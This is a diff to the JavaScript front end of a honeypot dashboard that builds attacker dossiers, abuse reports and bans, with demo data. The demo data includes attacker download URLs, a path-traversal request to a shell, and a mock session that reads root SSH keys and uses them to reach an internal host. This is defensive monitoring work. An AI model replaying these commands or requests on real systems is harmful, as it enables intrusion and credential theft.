@@ -1946,16 +2162,18 @@ const demoDossier=ip=>{
   return {...base,speciesId:sid,traps:base.tarpitSec?3:0,timeline:tl.reverse(),commands:base.sample||[],hosts:(base.sample||[]).some(x=>/\[link\]/.test(x))?['[link]']:[],images:[],tags:[base.species],
     keys:/authorized_keys/.test(base.sample||[])?['ssh-ed25519 SHA256:Demo7FakeKeyFingerprintDoNotUse']:[],
     thread:sid==='secrets'?{took:[{at:t0/1e3|0,what:'/.env'}],back:[{at:(t0/1e3|0)+259200,took:t0/1e3|0,ip:'198.51.100.23',from:'',what:'/.env',door:'mail (SMTP)',user:'billing',in:true,n:3}],used:[]}:null,
+    letin:sid==='miner'?{in:[{at:t0/1e3|0,user:'deploy',pw:'Harbor-Lamp-7',how:'tries',door:'SSH',n:2,cmds:0}],back:[{at:(t0/1e3|0)+93600,before:t0/1e3|0,ip:'198.51.100.23',user:'deploy',pw:'Harbor-Lamp-7',in:true}],used:[],common:[]}:null,
     fwAllowed:sid==='hijacker'?['203.0.113.60','198.51.100.23']:[],
     setpw:/passwd|chpasswd/.test(base.sample||[])?['root=koJ9…','superset=Tr9x…']:[],markers:/echo/.test(base.sample||[])?['__RP_A__','___GSCAN_END___']:[],payloads:(base.sample||[]).some(x=>/wget|curl/.test(x))?['/tmp/amd64','.i1']:[],
     samples:(base.sample||[]).some(x=>/wget|curl/.test(x))?[{path:'/var/.c/.s/.u',size:5120,sha256:'9f2c4e1ad0b7c3e85a61f04d2b9e7c13a58d06f4e2b1c9a7d3e5f08b6c4a2d91'}]:[],
     urls:(base.sample||[]).some(x=>/wget|curl/.test(x))?['http://185.220.101.4/b/amd64','http://45.95.147.200/static/install.sh']:[],emails:sid==='ransom'?['unlock@protonmail.example']:[],
     galah:sid==='dropper'?['GET /cgi-bin/.%2e/.%2e/bin/sh','POST /HNAP1/']:[],gopot:sid==='dropper'?['GET /deploy.json','FTP /backups/prod-secrets.json']:[],gopotHeld:sid==='dropper'?372:0,
+    real:ip==='203.0.113.24'?{order:'shell',own:false,since:'',trapFirst:(Date.now()/1e3|0)-9000,shell:(Date.now()/1e3|0)-8000,services:[{id:'ssh',n:4,first:(Date.now()/1e3|0)-1060,last:(Date.now()/1e3|0)-900,refused:true}]}:null,
     banned:true,ban:{active:true,left:'22h41m',scenario:'atlas-ice/honeypot-ban',known:true},reported:'',abuseScore:0,node:'Demo',family:fm?{name:fm.name,size:fm.size,peers:fm.members.map(m=>m.ip).filter(x=>x!==ip).slice(0,12)}:null,transcript:DEMO_REPLAY,
     abuse:{enabled:true,demo:true,categories:cats,contact:'abuse@example-isp.net',net:'EXAMPLE-ISP',org:'Example Hosting Ltd',country:'NL',kind:'hosting',mailSubject:'Abuse report: attacks from '+ip,mailBody:`Hello,\n\nthe address ${ip}, which belongs to your network, attacked a server we run.\n\nPlease look into it. We can share more logs if needed.\n`,comment:`Honeypot (ATLAS//ICE): ${base.logins?`SSH brute force (${base.logins} login attempts); `:''}${base.cmds?`${base.cmds} commands in a honeypot; `:''}${esc(base.species).toLowerCase()} behaviour.`}};
 };
 const reportText=d=>[`ATLAS//ICE dossier · ${d.name}`,`IP: ${d.ip} · ${d.country||'Unknown'}${d.regcc?` (registered in ${d.regcc})`:''}`,`Species: ${d.species} (${d.rarity})`,`First seen: ${d.first} · last seen: ${d.last}`,
-  d.seenOnly?'Never touched a trap: seen only in the feed.':`Tarpit: ${d.tarpitSec?dur(d.tarpitSec):'–'} · logins: ${d.logins} · commands: ${d.cmds}`,d.family?`Family: ${d.family.name} (${d.family.size} attackers)`:'',
+  d.gone?'Card no longer kept: this comes from the event log.':d.seenOnly?'Never touched a trap.':`Tarpit: ${d.tarpitSec?dur(d.tarpitSec):'–'} · logins: ${d.logins} · commands: ${d.cmds}`,d.family?`Family: ${d.family.name} (${d.family.size} attackers)`:'',
   (d.passwords||[]).length?`Credentials tried:\n  ${d.passwords.join('\n  ')}`:'',
   (d.transcript||[]).length?`Transcript:\n${d.transcript.map(c=>`${c.host||''}$ ${c.cmd}\n${c.out||''}${c.trunc?'[output cut — rest not kept]':''}`).join('\n')}`:((d.commands||[]).length?`Commands:\n  ${d.commands.join('\n  ')}`:''),
   (d.hosts||[]).length?`Download hosts: ${d.hosts.join(', ')}`:'',
@@ -1966,7 +2184,7 @@ const reportText=d=>[`ATLAS//ICE dossier · ${d.name}`,`IP: ${d.ip} · ${d.count
   (d.tools||[]).length?`Known program: ${d.tools.join(', ')}`:'',
   (d.markers||[]).length?`Script markers: ${d.markers.join(', ')}`:'',
   (d.payloads||[]).length?`Files dropped or run: ${d.payloads.join(', ')}`:'',
-  (d.samples||[]).length?`Samples kept (SHA-256): ${d.samples.map(x=>`${x.path} ${x.size} B ${x.sha256}`).join('; ')}`:'',
+  (d.samples||[]).length?`Files written or sent (SHA-256): ${d.samples.map(x=>`${x.path} ${x.size} B ${x.sha256}`).join('; ')}`:'',
   (d.urls||[]).length?`URLs tried:\n  ${d.urls.join('\n  ')}`:'',
   (d.emails||[]).length?`Emails left: ${d.emails.join(', ')}`:'',
   (d.galah||[]).length?`Asked the LLM honeypot:\n  ${d.galah.join('\n  ')}`:'',
@@ -1983,6 +2201,26 @@ const thrDos=c=>!c?'':`<h4 style="margin-top:10px">Bait passwords</h4><p class="
   ...(c.took||[]).map(x=>[x.at,`Found a password in ${esc(x.what)}${x.from?`, on the fake machine of ${thrIp(x.from)}`:''}`]),
   ...(c.back||[]).map(x=>[x.at,x.same?`Tried that password (${esc(x.what)}) on ${thrDoor(x)}`:`Its password (${esc(x.what)}) came back${x.took?`, ${thrAgo(x.at-x.took)} later,`:''} from ${thrIp(x.ip)}, on ${thrDoor(x)}`]),
   ...(c.used||[]).map(x=>[x.at,`Used a password given to ${thrIp(x.from)} (${esc(x.what)}) on ${thrDoor(x)}`])].sort((a,b)=>a[0]-b[0]).map(([t,x])=>`<li><time>${canT(t)}</time><span>${x}</span></li>`).join('')}</ul>${[...(c.back||[]),...(c.used||[])].some(x=>!x.same)?'<p class="dhelp">Two addresses sharing a password is a clue, not proof that they are the same person: stolen passwords get sold.</p>':''}`;
+const letPair=x=>`<span class="mono">${esc(x.user)} / ${esc(x.pw)}</span>`;
+const letHow={list:'a password it always accepts',tries:'after several attempts, its own or of others with this password',set:'a password that a visitor had set on the fake machine'};
+const letDos=c=>!c?'':`<h4 style="margin-top:10px">Let into the fake shell</h4><p class="dhelp">The fake shell is not a real machine: nothing was at risk, and you have nothing to do.</p><ul class="dtl dcan dlet">${[
+  ...(c.in||[]).map(x=>[x.at,`Let in${x.n>1?` ${it(x.n)} times`:''} on ${esc(x.door)} with ${letPair(x)}${letHow[x.how]?`, ${letHow[x.how]}`:''}. ${x.cmds?`It typed ${it(x.cmds)} command${x.cmds>1?'s':''}.`:'It typed nothing.'}`]),
+  ...(c.used||[]).map(x=>[x.at,`Tried ${letPair(x)}, which had let in ${thrIp(x.ip)} ${thrAgo(x.at-x.before)} earlier. ${x.in?'It got in too.':'It did not get in.'}`]),
+  ...(c.back||[]).map(x=>[x.at,`${thrIp(x.ip)} tried the same user and password (${letPair(x)}) ${thrAgo(x.at-x.before)} later. ${x.in?'It got in too.':'It did not get in.'}`])].sort((a,b)=>a[0]-b[0]).map(([t,x])=>`<li><time>${canT(t)}</time><span>${x}</span></li>`).join('')}</ul>${(c.common||[]).map(x=>`<p class="dhelp">${it(x.n)}${x.more?' or more':''} other addresses tried ${letPair(x)} too: a common pair, which says nothing about who they are.</p>`).join('')}${(c.back||[]).length+(c.used||[]).length?'<p class="dhelp">The same user and password from two addresses is a clue, not proof that they are the same person: many bots try the same lists.</p>':''}`;
+// what it did on the real server, and where it had been before
+const REAL={ssh:'real SSH',web:'websites',mail:'mail server',panel:'server panel',ftp:'FTP server',other:'server'};
+const realDos=(r,scan)=>{
+  if(!r)return'';
+  const times=s=>s.n>1?` ${it(s.n)} times, the last ${logWhen(s.last*1e3)}`:'';
+  const say=r.allowed?'This address is on your allowlist, so it is most likely you.':r.own?'This address was refused, but it also logged in on your real SSH in the last 7 days. If it is yours, there is nothing to do. If it is not, check the logins in the Perimeter deck now.'
+    :({shell:'It was in the fake shell first, then it came to your real server. Worth a look: this one kept going.',back:'It tried your real server, then got into the fake shell, then came back to the real one. Worth a look: this one kept going.',trap:'It met a trap first, then it came to your real server.',real:'It came to your real server first, and met a trap later.'}[r.order]
+      ||`It came straight to your real server: no trap has seen it${r.since?` since ${new Date(r.since+'T00:00:00Z').toLocaleDateString('en-GB',{day:'numeric',month:'long',timeZone:'UTC'})}, when the event log begins`:''}.`)+' No login from this address has worked in the last 7 days.';
+  const L=[];
+  if(r.trapFirst&&r.trapFirst!==r.shell)L.push([r.trapFirst,'First seen by a trap']);
+  if(r.shell)L.push([r.shell,'Got into the fake shell']);
+  for(const s of r.services||[])L.push([s.first,`${s.refused?'Refused on':'Blocked on'} your ${esc(REAL[s.id]||REAL.other)}${times(s)}`]);
+  return`<div class="noprint dreal${!r.allowed&&(r.order==='shell'||r.order==='back'||r.own)?' hot':''}"><h4>On your real server</h4><p class="dhelp">${say}${scan?` ${esc(scan)} scans the whole internet for research: ICE does not ban it, and you have nothing to do.`:''}</p><ul class="dtl dcan">${L.sort((a,b)=>a[0]-b[0]).map(([t,x])=>`<li><time>${logWhen(t*1e3)}</time><span>${x}</span></li>`).join('')}</ul></div>`;
+};
 const drawDossier=d=>{
   const r=RC[d.rarity]||'var(--accent)',sp=SPRITE[d.speciesId];
   const el=$('dosIn');el.style.setProperty('--r',r);
@@ -1991,14 +2229,15 @@ const drawDossier=d=>{
     <div><p class="kind">Attacker dossier · ${esc(d.node||'')}</p><h3 id="dosName">${esc(d.name)}</h3>
     <div class="meta" style="color:var(--dim);font-size:14px">${esc(d.species)} · <span style="color:${r}">${esc(d.rarity)}</span> · ${esc(d.country||'Unknown')}${d.regcc?` <span title="GeoIP places it here; its network is registered elsewhere">(registered in ${esc(d.regcc)})</span>`:''} · <span class="mono">${esc(d.ip)}</span></div></div>
     <button type="button" class="x" id="dosX">Close</button></div>
-    ${d.seenOnly?`<p class="cm" style="margin:10px 0">${(d.timeline||[]).length?'This IP never touched a trap: it only shows up in the feed, for example banned by CrowdSec on your real SSH. There is no trap data to show or to report.':'No data for this IP on this node.'}</p>`:''}
+    ${d.seenOnly&&!(d.real&&!d.gone)?`<p class="cm" style="margin:10px 0">${d.gone?'Its card is no longer kept, because ICE holds on to the most recent ones only. The timeline below comes from the event log.':(d.timeline||[]).length?'This IP never touched a trap: it only shows up in the feed, for example banned by CrowdSec on your real SSH. There is no trap data to show or to report.':'No data for this IP on this node.'}</p>`:''}
     <div class="dstats"${d.seenOnly?' hidden':''}><div><strong>${d.tarpitSec?dur(d.tarpitSec):'–'}</strong>in the tarpit</div><div><strong>${it(d.logins)}</strong>login attempts</div><div><strong>${it(d.cmds)}</strong>commands</div>
     <div><strong>${it((d.timeline||[]).length)}</strong>events</div><div><strong>${ago(d.first)}</strong>first seen</div><div><strong>${ago(d.last)}</strong>last seen</div></div>
     <div class="dflags">${d.ban&&d.ban.active?`<span class="dflag red">Banned${d.ban.left?` · ${esc(d.ban.left)} left`:''}${d.ban.scenario?` · ${esc(d.ban.scenario)}`:''}</span>`:d.banned?'<span class="dflag red">Banned on every port</span>':''}${d.reported?`<span class="dflag gr">Reported to AbuseIPDB ${ago(d.reported)}${d.abuseScore?` · confidence ${d.abuseScore}%`:''}</span>`:''}
-    ${d.reached?`<span class="dflag yl">Got as far as ${esc(d.reached)}, one of the fake servers</span>`:''}${(d.human||[]).length?`<span class="dflag yl">Human: ${esc(d.human.join('; '))}</span>`:''}${d.family?`<span class="dflag pk">Family: ${esc(d.family.name)} · ${it(d.family.size)} attackers</span>`:''}${(d.tools||[]).map(t=>`<span class="dflag pk">Program: ${esc(t)}</span>`).join('')}${(d.tags||[]).filter(t=>t!==d.species).map(t=>`<span class="dflag">${esc(t)}</span>`).join('')}${d.client?`<span class="dflag">${esc(d.client)}</span>`:''}</div>
+    ${d.reached?`<span class="dflag yl">Got as far as ${esc(d.reached)}, one of the fake servers</span>`:''}${(d.human||[]).length?`<span class="dflag yl">Human: ${esc(d.human.join('; '))}</span>`:''}${d.family?`<span class="dflag pk">Family: ${esc(d.family.name)} · ${it(d.family.size)} attackers</span>`:''}${(d.tools||[]).map(t=>`<span class="dflag pk">Program: ${esc(t)}</span>`).join('')}${(d.tags||[]).filter(t=>t!==d.species).map(t=>`<span class="dflag">${esc(t)}</span>`).join('')}${d.client?`<span class="dflag">${esc(d.client)}</span>`:''}${d.scanner?`<span class="dflag">Research scanner: ${esc(d.scanner)}</span>`:''}</div>
+    ${realDos(d.real,d.scanner)}
     ${(d.intents||[]).length?`<p class="dgoal">What it was after: ${d.intents.map(x=>`<b>${esc(x)}</b>`).join(' · ')}</p>`:''}
     <div class="dgrid">
-      <section><h4>Timeline</h4><ul class="dtl">${(d.timeline||[]).map(x=>`<li><time datetime="${esc(x.t)}">${esc(new Date(x.t).toLocaleString('en-GB',{month:'short',day:'numeric',hour:'2-digit',minute:'2-digit'}))}</time><span>${esc(x.msg)}</span></li>`).join('')||'<li><span></span><span>Nothing recorded yet.</span></li>'}</ul></section>
+      <section${d.real&&!(d.timeline||[]).length?' hidden':''}><h4>Timeline</h4><ul class="dtl">${(d.timeline||[]).map(x=>`<li><time datetime="${esc(x.t)}">${esc(new Date(x.t).toLocaleString('en-GB',{month:'short',day:'numeric',hour:'2-digit',minute:'2-digit'}))}</time><span>${esc(x.msg)}</span></li>`).join('')||'<li><span></span><span>Nothing recorded yet.</span></li>'}</ul></section>
       <section${d.seenOnly?' hidden':''}><h4>What it typed</h4><pre class="dterm" id="dosTerm">${(d.passwords||[]).map(p=>`<span class="pw">login ${esc(p)}</span>`).join('\n')}${(d.passwords||[]).length&&(d.commands||[]).length?'\n':''}${(d.commands||[]).map(c=>'$ '+esc(c)).join('\n')||((d.passwords||[]).length?'':d.tarpitSec?'(nothing: it stayed stuck in the tarpit)':'(nothing: it never reached the fake shell)')}</pre>
       ${(d.hosts||[]).length||(d.images||[]).length?`<h4 style="margin-top:10px">Downloads from</h4><div class="tchips">${[...(d.hosts||[]),...(d.images||[]).map(i=>'image '+i)].map(h=>`<span class="tchip">${esc(h)}</span>`).join('')}</div>`:''}
       ${(d.keys||[]).length?`<h4 style="margin-top:10px">SSH keys it planted</h4><div class="tchips">${d.keys.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
@@ -2006,10 +2245,11 @@ const drawDossier=d=>{
       ${(d.downloaders||[]).length?`<h4 style="margin-top:10px">Renamed downloaders</h4><div class="tchips">${d.downloaders.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
       ${(d.setpw||[]).length?`<h4 style="margin-top:10px">Passwords it set</h4><div class="tchips">${d.setpw.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
       ${canDos(d.canary)}
-      ${thrDos(d.thread)}
+      <div class="noprint">${letDos(d.letin)}</div>
+      <div class="noprint">${thrDos(d.thread)}</div>
       ${(d.markers||[]).length?`<h4 style="margin-top:10px">Script markers</h4><div class="tchips">${d.markers.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
       ${(d.payloads||[]).length?`<h4 style="margin-top:10px">Files dropped or run</h4><div class="tchips">${d.payloads.map(f=>`<span class="tchip">${esc(f)}</span>`).join('')}</div>`:''}
-      ${(d.samples||[]).length?`<h4 style="margin-top:10px">Payloads it wrote, kept as samples</h4><div class="tchips">${d.samples.map(x=>`<span class="tchip" title="SHA-256 ${esc(x.sha256)}">${esc(x.path)} · ${x.size>=1024?(x.size/1024).toFixed(1)+' KB':x.size+' B'} · ${esc(x.sha256.slice(0,12))}…</span>`).join('')}</div>`:''}
+      ${(d.samples||[]).length?`<h4 style="margin-top:10px">Files it wrote or sent</h4><div class="tchips">${d.samples.map(x=>`<span class="tchip" title="SHA-256 ${esc(x.sha256)}">${esc(x.path)} · ${x.size>=1024?(x.size/1024).toFixed(1)+' KB':x.size+' B'} · ${esc(x.sha256.slice(0,12))}…${x.hashOnly?' · not kept':''}</span>`).join('')}</div>`:''}
       ${(d.urls||[]).length?`<h4 style="margin-top:10px">URLs it tried to download</h4><div class="tchips">${d.urls.map(u=>`<span class="tchip" style="overflow-wrap:anywhere">${esc(u)}${(d.urlInfo||[]).some(x=>x.url===u&&x.hidden)?' · decoded':''}</span>`).join('')}</div>`:''}
       ${(d.emails||[]).length?`<h4 style="margin-top:10px">Emails it left</h4><div class="tchips">${d.emails.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
       ${(d.galah||[]).length?`<h4 style="margin-top:10px">Asked the LLM honeypot</h4><div class="tchips">${d.galah.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
@@ -2017,7 +2257,7 @@ const drawDossier=d=>{
       ${d.family&&d.family.peers.length?`<h4 style="margin-top:10px">Same family</h4><div class="tchips">${d.family.peers.map(p=>`<button type="button" class="tchip" data-ip="${esc(p)}">${esc(p)}</button>`).join('')}</div>`:''}</section>
     </div>
     <div class="dabuse"${d.seenOnly?' hidden':''}><h4 style="margin:0 0 4px;font-size:14px;color:var(--dim)">Report</h4>
-      <h5 class="rhead">AbuseIPDB</h5>
+      <h5 class="rhead">AbuseIPDB ${abuseLink(d.ip)}</h5>
       <div class="tchips" style="align-items:center"><span style="font-size:14px">Categories:</span>${(ab.categories||[]).map(c=>`<span class="tchip">${esc(c)}</span>`).join('')}</div>
       <p class="cm">${esc(ab.comment||'')}</p>
       <div class="dacts"><button type="button" class="pri" id="dosRep" ${!ab.enabled||d.reported&&Date.now()-Date.parse(d.reported)<16*60000?'disabled':''}>${d.reported?'Report again':'Report to AbuseIPDB'}</button>
@@ -2034,7 +2274,7 @@ const drawDossier=d=>{
       <button type="button" id="dosMailCopy" ${ab.mailBody?'':'disabled'}>Copy the report text</button></div>
       <div class="dacts" style="margin-top:10px"><button type="button" id="dosCopy">Copy as text</button><button type="button" id="dosPrint">Print / save as PDF</button></div>
       <div id="dosMsg" role="status">${ab.enabled?'The AbuseIPDB comment names no host of yours and quotes nothing the attacker typed. Nothing is sent without a click.':'Set ABUSEIPDB_KEY (sudo atlas-ice reconfigure) to report to AbuseIPDB from here.'}</div></div>
-    <div class="dabuse"><h4 style="margin:14px 0 4px;font-size:14px;color:var(--dim)">Ban</h4>
+    <div class="dabuse"${d.real&&(d.real.own||d.real.allowed)?' hidden':''}><h4 style="margin:14px 0 4px;font-size:14px;color:var(--dim)">Ban</h4>
       ${d.ban&&d.ban.active?`<p class="cm">Banned by ${esc(d.ban.scenario||'CrowdSec')}${d.ban.left?` · ${esc(d.ban.left)} left`:''}.</p>
       <div class="dacts"><button type="button" id="dosUnban">Lift the ban</button></div>`
       :d.ban&&!d.ban.known?`<p class="cm">CrowdSec is not answering: the ban state cannot be read right now.</p>`:
@@ -2370,8 +2610,7 @@ const demo=()=>{
     prompts:[['write a convincing bank login email in italian',9],['generate 500 fake product reviews',4],['translate this to russian',2]].map(([k,n])=>({k,n})),
     heists:[['0x8f2a6b91c04e7d35a2b4f0c1e9d8a7b6c5d4e3f2',3],['0x1d9c0e44bbf2a7c03e5f6d7a8b9c0d1e2f3a4b5c',1]].map(([k,n])=>({k,n}))},last:null};
   BOSSES=[{name:'Grumpy Human Operator #217',country:'Romania',ip:'185.12.x.x',secs:1260,date:new Date(now-864e5).toISOString(),cmds:[{cmd:'ls -la',out:'total 32\ndrwx------ 5 root root 4096 .\n-rw-r--r-- 1 root root  220 notes.txt'},{cmd:'cat notes.txt',out:'remember: backup key in /root/.ssh'},{cmd:'ls /root/.ssh',out:'authorized_keys  id_rsa  known_hosts'},{cmd:'ssh -i /root/.ssh/id_rsa backup@10.0.0.4',out:'ssh: connect to host 10.0.0.4 port 22: Connection timed out'}]}];
-  $('mdeck').hidden=$('pdeck').hidden=$('cdeck').hidden=location.hash==='#public';
-  $('cityLink').hidden=true; // the city needs a brain
+  decks(location.hash!=='#public',false);
   if(location.hash==='#public'){PUBLIC=true;for(const id of ['unlockRow','demoBox','bossBox'])$(id).hidden=true;$('credit').hidden=false;$('stat').textContent='Demo of the public page'}
   const ag=m=>new Date(now-m*60000).toISOString();
   ARMED=[...DECOY,...AITRAP].map(x=>x[0]).filter(x=>!['galah','gopot','ftp'].includes(x)); // a server without the companions
@@ -2413,19 +2652,20 @@ const live=st=>{
   S={...S,...st};
   if(st.home){HOME=[st.home.lat,st.home.lon];setHome(...HOME)}
   const name=st.home&&st.home.name||'node';
-  $('stat').textContent=`LIVE · ${name}`;
+  stat(`LIVE · ${name}`,true);
   $('note').textContent='';
   [...(S.feed||[])].reverse().forEach(line);
+  if(!feed.children.length)feed.innerHTML='<p class="empty">No events yet: give the traps a few hours. New ones appear here by themselves.</p>';
   for(const e of [...(S.feed||[])].reverse())if(!e.kind&&e.lat!=null&&e.lon!=null&&e.t&&Date.now()-Date.parse(e.t)<36e5){RECENT.push([Date.parse(e.t),e.lat,e.lon,e.stage]);if(RECENT.length>300)RECENT.shift()}
   if(S.feed&&S.feed[0])$('last').textContent=S.feed[0].country;
   draw();
   if(st.game){G=st.game;drawGame()}
-  PUBLIC=!!st.public;$('helpPriv').hidden=PUBLIC;
+  PUBLIC=!!st.public;decks(!PUBLIC,true);$('helpPriv').hidden=PUBLIC;
   if(PUBLIC){for(const id of ['unlockRow','demoBox'])$(id).hidden=true;$('credit').hidden=false;
     $('note').textContent='A real server, live. Every attack shown here hit a trap.'}
   B=st.bestiary||null;WALLS=st.walls||null;BOSSES=st.bosses||[];DEC=st.decoys||null;ARMED=Array.isArray(st.armed)?st.armed:null;FAM=st.families||null;LIVE=true;drawBestiary();drawWall();drawBosses();drawDecoys();drawFamilies();drawReports();loadCanary();
   if(!PUBLIC&&st.version){$('ver').textContent=st.version;$('ver').hidden=false} // not on the public page: no need to tell visitors
-  if(!PUBLIC){$('mdeck').hidden=$('pdeck').hidden=$('cdeck').hidden=$('logLink').hidden=false;$('labLink').hidden=$('bdLink').hidden=false;$('setBtn').hidden=false;openHash()}
+  if(!PUBLIC){$('logLink').hidden=$('bdLink').hidden=false;$('setBtn').hidden=false;openHash()}
   LIVES=st.live||[];if(!S.replay||!S.replay.length){replay=[];play()}setReplay(S.replay,S.replayIp,st.replayInfo);onLive(LIVES);
   const es=new EventSource('api/events');
   es.addEventListener('ev',m=>{const d=JSON.parse(m.data);Object.assign(S,{now:d.now,seconds:d.seconds,bans:d.bans,ai:d.ai,community:d.community});onEvent(d.ev,true);logLive(d.ev)});
@@ -2440,11 +2680,11 @@ const live=st=>{
   es.addEventListener('replay',m=>{const d=JSON.parse(m.data);setReplay(d.replay,d.ip,d.info)});
   es.addEventListener('live',m=>onLive(JSON.parse(m.data)));
   es.addEventListener('canary',m=>{CAN=JSON.parse(m.data);drawCanary()});
-  es.onerror=()=>{$('stat').textContent=`Reconnecting to ${name}…`};
-  es.onopen=()=>{$('stat').textContent=`LIVE · ${name}`};
+  es.onerror=()=>{stat(`Reconnecting to ${name}…`)};
+  es.onopen=()=>{stat(`LIVE · ${name}`,true)};
 };
 
-fetch('api/state',{cache:'no-store'}).then(r=>{if(!r.ok)throw 0;return r.json()}).then(live).catch(demo);
+fetch('api/state',{cache:'no-store'}).then(r=>{if(!r.ok)throw 0;return r.json()}).then(live).catch(()=>{demo();openHash()});
 }
 </script>
 </body>
